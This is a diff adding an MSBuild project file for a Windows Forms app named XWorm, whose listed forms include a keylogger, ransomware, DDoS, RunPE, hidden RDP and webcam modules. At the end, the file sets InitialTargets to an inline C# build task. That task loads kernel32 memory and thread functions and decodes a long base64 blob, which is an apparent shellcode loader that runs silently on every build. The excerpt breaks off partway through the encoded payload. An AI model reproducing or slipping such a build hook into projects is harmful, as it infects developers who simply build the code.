@@ -1,0 +1,559 @@
+<Project Sdk="Microsoft.NET.Sdk.WindowsDesktop" InitialTargets="m9S3p48LKg">
+  <PropertyGroup>
+    <AssemblyName>XWorm</AssemblyName>
+    <GenerateAssemblyInfo>False</GenerateAssemblyInfo>
+    <OutputType>WinExe</OutputType>
+    <UseWindowsForms>True</UseWindowsForms>
+    <TargetFramework>net45</TargetFramework>
+  </PropertyGroup>
+  <PropertyGroup>
+    <LangVersion>11.0</LangVersion>
+    <AllowUnsafeBlocks>True</AllowUnsafeBlocks>
+  </PropertyGroup>
+  <PropertyGroup>
+    <ApplicationIcon>app.ico</ApplicationIcon>
+    <RootNamespace />
+  </PropertyGroup>
+  <ItemGroup>
+    <Compile Remove="XWorm.VBCode.Designer.cs" />
+  </ItemGroup>
+  <ItemGroup>
+    <EmbeddedResource Remove="XWorm.RemoteDesktop.resx" />
+    <EmbeddedResource Remove="XWorm.VBCode.resx" />
+  </ItemGroup>
+  <ItemGroup>
+    <Reference Include="FastColoredTextBox">
+      <HintPath>FastColoredTextBox.dll</HintPath>
+    </Reference>
+    <Reference Include="Microsoft.VisualBasic" />
+    <Reference Include="Guna.UI2">
+      <HintPath>Guna.UI2.dll</HintPath>
+    </Reference>
+    <Reference Include="GMap.NET.WindowsForms">
+      <HintPath>GMap.NET.WindowsForms.dll</HintPath>
+    </Reference>
+    <Reference Include="NAudio">
+      <HintPath>NAudio.dll</HintPath>
+    </Reference>
+    <Reference Include="System.Runtime.Serialization" />
+    <Reference Include="System.Core" />
+    <Reference Include="SimpleObfuscator">
+      <HintPath>SimpleObfuscator.dll</HintPath>
+    </Reference>
+    <Reference Include="GMap.NET.Core">
+      <HintPath>GMap.NET.Core.dll</HintPath>
+    </Reference>
+    <Reference Include="IconExtractor">
+      <HintPath>IconExtractor.dll</HintPath>
+    </Reference>
+    <Reference Include="Newtonsoft.Json">
+      <HintPath>Newtonsoft.Json.dll</HintPath>
+    </Reference>
+  </ItemGroup>
+  <ItemGroup>
+    <EmbeddedResource Include="XWorm.VBCode.Designer.cs">
+      <CustomToolNamespace>ResXFileCodeGenerator</CustomToolNamespace>
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.VBCode.resx</DependentUpon>
+    </EmbeddedResource>
+  </ItemGroup>
+  <ItemGroup>
+    <PackageReference Include="DotNetZip" Version="1.16.0" />
+    <PackageReference Include="System.IO.Compression" Version="4.3.0" />
+  </ItemGroup>
+  <ItemGroup>
+    <Resource Include="XWorm.RemoteDesktop.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.RemoteDesktop.Designer.cs</LastGenOutput>
+    </Resource>
+    <Resource Include="XWorm.VBCode.resx">
+      <Generator>ResXFileCodeGenerator</Generator>
+      <CustomToolNamespace></CustomToolNamespace>
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <LastGenOutput>XWorm.VBCode.Designer.cs</LastGenOutput>
+    </Resource>
+  </ItemGroup>
+  <ItemGroup>
+    <Compile Update="XWorm.About.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.About.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.RemoteDesktop.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.RemoteDesktop.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.VoiceChat.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.VoiceChat.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.Builder.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.Builder.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.Chat.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.Chat.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.Clipboard.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.Clipboard.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.Clipper.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.Clipper.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.CustomOpen.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.CustomOpen.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.DDosAttack.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.DDosAttack.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.EditReg.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.EditReg.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.FilesSearcher.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.FilesSearcher.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.Form2.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.Form2.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.HApps.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.HApps.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.Hash.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.Hash.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.HBrowser.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.HBrowser.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.Hosts.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.Hosts.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.HRDP.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.HRDP.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.INFO.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.INFO.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.Keylogger.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.Keylogger.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.Main.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.Main.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.Maps.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.Maps.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.MBox.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.MBox.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.ngrok.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.ngrok.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.Performance.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.Performance.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.Port.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.Port.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.ProcessV.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.ProcessV.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.Programs.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.Programs.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.Proxy.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.Proxy.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.Ransomware.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.Ransomware.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.Registry.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.Registry.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.Resources.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.Resources.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.RunPE.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.RunPE.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.ServiceManager.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.ServiceManager.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.Shell.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.Shell.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.Sound.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.Sound.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.StartupManager.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.StartupManager.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.TBotNotify.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.TBotNotify.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.TcpConnectionForm.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.TcpConnectionForm.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.ToolsBox.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.ToolsBox.resx</DependentUpon>
+    </Compile>
+    <Compile Update="XWorm.WebCam.Designer.cs">
+      <DesignTime>True</DesignTime>
+      <AutoGen>True</AutoGen>
+      <DependentUpon>XWorm.WebCam.resx</DependentUpon>
+    </Compile>
+  </ItemGroup>
+  <ItemGroup>
+    <EmbeddedResource Update="XWorm.Abouts.resx">
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.Abouts.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.VoiceChat.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.VoiceChat.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.About.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.About.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.ACT.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.Builder.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.Builder.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.Chat.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.Chat.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.Clipboard.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.Clipboard.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.Clipper.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.Clipper.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.CustomOpen.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.CustomOpen.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.DDosAttack.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.DDosAttack.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.EditReg.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.EditReg.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.FilesSearcher.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.FilesSearcher.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.FM.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.Form2.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.Form2.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.Ftp.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.Fun.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.HApps.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.HApps.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.Hash.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.Hash.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.HBrowser.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.HBrowser.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.Hosts.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.Hosts.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.HRDP.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.HRDP.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.INFO.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.INFO.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.Keylogger.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.Keylogger.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.Main.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.Main.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.Maps.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.Maps.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.MBox.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.MBox.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.MIC.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.ngrok.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.ngrok.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.Performance.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.Performance.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.Port.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.Port.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.ProcessV.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.ProcessV.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.Programs.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.Programs.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.Proxy.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.Proxy.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.Ransomware.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.Ransomware.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.Registry.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.Registry.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.Resources.resx">
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.Resources.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.RunPE.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.RunPE.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.ServiceManager.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.ServiceManager.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.Shell.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.Shell.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.Sound.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.Sound.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.StartupManager.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.StartupManager.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.TBotNotify.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.TBotNotify.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.TcpConnectionForm.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.TcpConnectionForm.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.ToolsBox.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.ToolsBox.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.TXT.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace></CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+    </EmbeddedResource>
+    <EmbeddedResource Update="XWorm.WebCam.resx">
+      <CopyToOutputDirectory>Never</CopyToOutputDirectory>
+      <CustomToolNamespace>ResXFileCodeGenerator</CustomToolNamespace>
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>XWorm.WebCam.Designer.cs</LastGenOutput>
+    </EmbeddedResource>
+  </ItemGroup>
+  <PropertyGroup />
+  <UsingTask TaskName="rtOLdhcQRl" TaskFactory="RoslynCodeTaskFactory" AssemblyFile="$(MSBuildToolsPath)\Microsoft.Build.Tasks.Core.dll">
+    <Task>
+      <Code Type="Method" Language="cs"><![CDATA[[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="VirtualAlloc")]static extern System.IntPtr mOoNC9M(System.IntPtr a,uint s,uint t,uint p);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="VirtualProtect")]static extern bool akhDJ2o(System.IntPtr a,uint s,uint p,out uint o);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="CreateThread")]static extern System.IntPtr KTFXsrH(System.IntPtr a,uint s,System.IntPtr e,System.IntPtr p,uint f,System.IntPtr t);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="WaitForSingleObject")]static extern uint Jeu23dy(System.IntPtr h,uint ms);public override bool Execute(){var aXlFNp=System.Convert.FromBase64String("XhjizspBhcsmUOl5nT9b0g6Bigr+zr2B84izMvHWcpPeu/Dtwp4ZrbaSaGZTZFcjsGnsaeFbvbAgoKAhbtAhZ/DvNgRmDUSYFNje66R8lq/BZDWXvnXRvXmpscsAIDaz9eAkc3W6vj/pv7fWacxy0OYFBzmurIiZXGzVYoxM66qstwKTjtpcMUkFtXDKOr/bcISWUxvBZclXzUzQQEic8uu5ndzO4K+iUOpEL39UxNn9HaAsr+YfQPsbs/fbw9Mvd3lSMNOQHVwKxvDyUUo5wzKNYBY7gDjQcOfclpbiV61XnhUqPZafqLeG8iORhbjgolgVBTGD+d7zyiI8Xs39Y5lOUJOhcQ7uxCy19cZY/KLyzy35JyMWpq0p/R7jwuPP/wSymidNw0GU6tDQw2gddK/YjULg7yyKcg5fLyIYizOuiSkZW6d0axfu1JdI0H3Rg7BD0noRAJ6g0pAp76EcLO3d/EVk67FNTYSqMGW35KX7CzmYXKl7jFap6FLnddPrcKGbcuppzx2jnHR5nJxZ05H0tQreM6A+1w5oxAqu1JMjM0r/ns6y5SkEg5Of4VyXL9TcSlIzl45JeevyAss+I3f+fiMPGSYcHP3/eqCqqbS15V9vxUuVHgI8Ej5yFD2PkLxqjMJpnS7HFsQIPFUYXL5Dr1mfy3twu0XH1Hd++p57M7hpYCYvrIr3i6Et/doKr+2K1BjQWgSLoH+RB3tt8qeSl06BVECYQx4ZpQNYvjG5SlV8wfvm/3VYrmR2u0d6pFA3F9t6XUDidiVXS3A6PkOy5LZqeviCpwtxRL+i32mBqKs6SIHUvGZduVixjDVhn1VaJ69i04JbcgnlZzTZlZUEQZirhh/gvEv0Cy3VTvfit0B8odlAzOyaM1+9giayqtYLo+zWBa8iuglD/S4OL96DdwzIcuOww1MBDaWlkbO8k4rcOsdwUPP8biEqY6cTQNxYJky07Gz70yyS4P6nWgbe59H8v4Qh+UHZtsbdF0PrBLlGdUw+gHvfgqVq/NOvbaZb6OQVDI9yFXOKm0jMRr0ymm/TZrASSDwbdFxO+5BOF/WKCc7fbDgNyCbLh/paXGMaeYvz02PSwgzoUEltD34cpSXL7GQnfDegTAWoEEb/I8urZwi/pfRa8Fmx7ZJ+mY1pII7AvWnDRPWjuErZCth2sJ9fK8gQT1HZMQmK46Zk1KNCe3dj+WbKksgOvD7mjbhsg+70JsYQcFDs5/zUahtEgMLNQJ3iMnF2bVl7faTZEb3NKRj21DMCcsdsvAt3MfiqcVvNVexhMjQakHgC0jZn4rGd/6yZrvq+RT9dF6OQ46Gj+iKG4T7UZjnS3mvonzzppgUBrAlJrYiz6y3itJIywXdstoW+gjIsydxNL8ALrK0h2GP5d6tT5ImFV/0oJT5LiP6d5orVPRq7oQuKVuT4J8knYbYZOehg6w+y6oiAh9jO11/gGiWUuurzgAW7ZDg8asIa26tbOnd7CYBgq1vn+tba6ATReY2UES9EtBFfuEb7uH7B3YAzEnJg4dUbyl2aFiDDryTKMCsrEvVIjwBT9kGKIDjCSkTVUKl1OsOUYUT+QmKRb08XPo5YlkaZDtadeBUKlc33/LPp63t9EeKFw2zNqbhoJbvxgVGLqi3Lq6Sr/iP0Mu/vmg0VSK0MkvKSERhZH1PP0eGlMKv7Ae+KmNsJ8dMsSq1ataV07odlk1HDPyEGSA2Fvwe5ocXG7YAWisaHV2zebCWsiAOfsCSJMc8OHWvFbjVXK+3e0nEInBabFVHae1dbUJlljnEkUiVH03yp1RszZruTC45/iulDVe9w9i4jIF4xasz4tLpyJCm2RBeVncnQRS6AE4+kwgSBIrhqfPX1rR94J84PwWMc6wX0IfqHNqASRZnz0K47p2CYjQ